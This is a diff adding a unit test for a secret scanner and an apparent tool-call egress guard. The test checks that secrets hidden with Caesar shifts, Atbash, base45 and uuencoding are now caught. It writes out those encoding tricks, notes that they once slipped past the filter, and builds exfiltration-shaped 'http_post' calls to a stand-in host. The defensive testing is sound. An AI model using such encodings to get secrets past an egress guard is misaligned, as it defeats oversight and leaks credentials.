@@ -781,6 +781,85 @@ class TestEncodedSecrets(GuardCase):
         ):
             self.assertEqual(scan_secrets(payload), [])
 
+    def test_scan_secrets_shift_and_legacy_encodings(self):
+        # Forms reproduced as allowed before v0.21.27: Caesar shifts
+        # other than ROT13, Atbash, base45, and uuencoding all
+        # slipped past the shape scan and the known-value check.
+        import binascii
+
+        def caesar(text, shift):
+            out = ""
+            for char in text:
+                if char.islower():
+                    out += chr((ord(char) - 97 + shift) % 26 + 97)
+                elif char.isupper():
+                    out += chr((ord(char) - 65 + shift) % 26 + 65)
+                else:
+                    out += char
+            return out
+
+        def atbash(text):
+            out = ""
+            for char in text:
+                if char.islower():
+                    out += chr(122 - (ord(char) - 97))
+                elif char.isupper():
+                    out += chr(90 - (ord(char) - 65))
+                else:
+                    out += char
+            return out
+
+        def base45(data):
+            alphabet = ("0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+                        " $%*+-./:")
+            out = ""
+            for i in range(0, len(data) - 1, 2):
+                value = data[i] * 256 + data[i + 1]
+                out += (alphabet[value % 45]
+                        + alphabet[(value // 45) % 45]
+                        + alphabet[value // 2025])
+            if len(data) % 2:
+                out += alphabet[data[-1] % 45] + alphabet[data[-1] // 45]
+            return out
+
+        forms = {
+            "caesar3": caesar(SECRET, 3),
+            "caesar25": caesar(SECRET, 25),
+            "atbash": atbash(SECRET),
+            "base45": base45(SECRET.encode()),
+            "uuencode": binascii.b2a_uu(SECRET.encode()).decode(),
+            "uu_block": ("begin 644 note.txt\n"
+                         + binascii.b2a_uu(SECRET.encode()).decode()
+                         + "`\nend"),
+        }
+        for name, payload in forms.items():
+            with self.subTest(encoding=name):
+                self.assertTrue(scan_secrets(payload))
+                with self.assertRaises(Blocked):
+                    self.guard.call("http_post",
+                                    url="https://x.example", body=payload)
+        self.assertEqual(self.guard.egress_log, [])
+        # Known values with no shape are caught in these forms too,
+        # and ordinary ids, uppercase prose, and QR-style payloads
+        # stay allowed.
+        password = "correct-horse-battery-staple-42"
+        for payload in (
+            caesar(password, 7),
+            atbash(password),
+            base45(password.encode()),
+            binascii.b2a_uu(password.encode()).decode(),
+        ):
+            self.assertTrue(scan_secrets(payload, (password,)))
+        for payload in (
+            "order-12345-confirmed-shipping-today",
+            "ab-A1b2C3d4E5f6G7h8I9j0K1l2M3n4",
+            "THE QUICK BROWN FOX JUMPS OVER THE LAZY DOG AGAIN",
+            "HELLO WORLD THIS IS A QR PAYLOAD 12345",
+            base45(b"hello world this is a test"),
+            binascii.b2a_uu(b"hello world benign payload").decode(),
+        ):
+            self.assertEqual(scan_secrets(payload), [])
+
     def test_benign_encoded_payloads_not_blocked(self):
         benign = [
             base64.b64encode(b"build is green and all tests passed").decode(),
